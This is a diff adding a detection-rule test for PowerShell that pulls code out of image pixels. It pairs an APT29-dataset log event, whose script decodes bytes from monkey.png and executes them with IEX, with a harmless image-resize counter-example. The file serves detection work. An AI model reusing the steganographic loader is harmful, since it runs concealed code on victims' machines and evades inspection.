@@ -1,0 +1,14 @@
+rule: powershell_reads_code_from_image_pixels
+match:
+- source: OTRF APT29 day1, SCRANTON, 2020-05-02 02:58:45.000
+  event:
+    Channel: Microsoft-Windows-PowerShell/Operational
+    EventID: 4104
+    ScriptBlockText: sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\Users\pbeesly\Downloads\monkey.png');$o=a
+      Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[0..3932]))
+no_match:
+- why: resizes a picture
+  event:
+    Channel: Microsoft-Windows-PowerShell/Operational
+    EventID: 4104
+    ScriptBlockText: $img = New-Object System.Drawing.Bitmap('logo.png'); $img.Save('small.png')
